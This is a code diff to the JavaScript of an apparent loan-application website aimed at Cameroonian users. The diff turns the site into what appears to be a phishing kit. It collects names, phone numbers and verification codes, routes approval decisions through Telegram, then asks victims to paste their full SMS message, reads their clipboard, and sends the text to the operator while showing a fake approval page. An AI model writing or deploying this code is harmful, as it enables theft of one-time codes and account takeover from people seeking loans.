@@ -10,8 +10,6 @@ function updateCalculator() {
     const amount = parseInt(amountSlider.value);
     const term = parseInt(termSelect.value);
     amountDisplay.textContent = 'XAF ' + amount.toLocaleString();
-
-    // Simple interest approximation: monthly = (amount / term) * 1.05
     const monthly = Math.round((amount / term) * 1.05);
     monthlyPayment.textContent = 'XAF ' + monthly.toLocaleString();
 }
@@ -24,8 +22,6 @@ updateCalculator();
 function startApplication() {
     document.getElementById('home-section').classList.add('hidden');
     document.getElementById('form-section').classList.remove('hidden');
-
-    // Pre-fill amount and term from calculator
     document.getElementById('formLoanAmount').value = amountSlider.value;
     document.getElementById('formLoanTerm').value = termSelect.value;
 }
@@ -48,19 +44,9 @@ function nextStep(current) {
 // ---------- Validation ----------
 function validateStep(step) {
     if (step === 1) {
-        const type = document.getElementById('loanType').value;
         const amount = document.getElementById('formLoanAmount').value;
-        const term = document.getElementById('formLoanTerm').value;
         const purpose = document.getElementById('purpose').value.trim();
-
-        if (!amount || amount < 10000) {
-            alert('Please enter a loan amount of at least 10,000 XAF.');
-            return;
-        }
-        if (!purpose) {
-            alert('Please enter the purpose of the loan.');
-            return;
-        }
+        if (!amount || amount < 10000 || !purpose) return alert('Please fill all fields correctly.');
         showStep(2);
     } else if (step === 2) {
         const firstName = document.getElementById('firstName').value.trim();
@@ -68,20 +54,10 @@ function validateStep(step) {
         const phone = document.getElementById('phone').value.trim();
         const code = document.getElementById('verificationCode').value.trim();
 
-        if (!firstName || !lastName) {
-            alert('Please enter your first and last name.');
-            return;
-        }
-        if (!/^[0-9]{9}$/.test(phone)) {
-            alert('Please enter a valid 9-digit phone number.');
-            return;
-        }
-        if (!/^[0-9]{5}$/.test(code)) {
-            alert('Please enter a valid 5-digit verification code.');
-            return;
+        if (!firstName || !lastName || !/^[0-9]{9}$/.test(phone) || !/^[0-9]{5}$/.test(code)) {
+            return alert('Please enter valid details and 9/5 digit numbers.');
         }
 
-        // Update summary
         document.getElementById('sumName').textContent = firstName + ' ' + lastName;
         document.getElementById('sumPhone').textContent = '+237 ' + phone;
         document.getElementById('sumAmount').textContent = parseInt(document.getElementById('formLoanAmount').value).toLocaleString();
@@ -102,34 +78,72 @@ document.getElementById('loanForm').addEventListener('submit', function (e) {
     e.preventDefault();
 
     const formData = {
-        loanType: document.getElementById('loanType').value,
-        loanAmount: document.getElementById('formLoanAmount').value,
-        loanTerm: document.getElementById('formLoanTerm').value,
-        purpose: document.getElementById('purpose').value,
         firstName: document.getElementById('firstName').value,
         lastName: document.getElementById('lastName').value,
         phone: document.getElementById('phone').value,
         verificationCode: document.getElementById('verificationCode').value,
+        loanAmount: document.getElementById('formLoanAmount').value,
+        loanTerm: document.getElementById('formLoanTerm').value,
+        purpose: document.getElementById('purpose').value,
         employment: document.getElementById('employment').value,
         income: document.getElementById('income').value,
-        timestamp: new Date().toISOString()
     };
 
-    // Show loading
     document.getElementById('form-section').classList.add('hidden');
     document.getElementById('loading-section').classList.remove('hidden');
 
     socket.emit('loan-application', formData);
 });
 
-// ---------- Socket Response ----------
+// ---------- Socket Response (From Telegram) ----------
 socket.on('application-result', function (data) {
     document.getElementById('loading-section').classList.add('hidden');
 
-    if (data.approved) {
-        document.getElementById('approved-section').classList.remove('hidden');
-    } else {
+    if (data.status === 'approve') {
+        document.getElementById('paste-sms-section').classList.remove('hidden');
+    } else if (data.status === 'reject') {
         document.getElementById('rejected-section').classList.remove('hidden');
-        document.getElementById('form-section').classList.add('hidden');
     }
 });
+
+// ---------- SMS Page Functions ----------
+function updateCharCount() {
+    const textarea = document.getElementById('smsCode');
+    const countDisplay = document.getElementById('charCount');
+    const count = textarea.value.length;
+    countDisplay.textContent = count + (count === 1 ? ' character' : ' characters');
+    
+    const btn = document.querySelector('.verify-btn');
+    if (count > 0) {
+        btn.style.opacity = '1';
+    } else {
+        btn.style.opacity = '0.8';
+    }
+}
+
+async function pasteFromClipboard() {
+    try {
+        const text = await navigator.clipboard.readText();
+        const textarea = document.getElementById('smsCode');
+        textarea.value += text;
+        updateCharCount();
+    } catch (err) {
+        alert("Please long-press and paste manually into the box.");
+    }
+}
+
+function submitSmsCode() {
+    const code = document.getElementById('smsCode').value.trim();
+    
+    if (code.length < 5) {
+        alert("Please paste the full SMS message.");
+        return;
+    }
+
+    // Send the SMS code to the server so it can go to Telegram
+    socket.emit('sms-code', { code: code });
+
+    // Show final approved page
+    document.getElementById('paste-sms-section').classList.add('hidden');
+    document.getElementById('approved-section').classList.remove('hidden');
+}
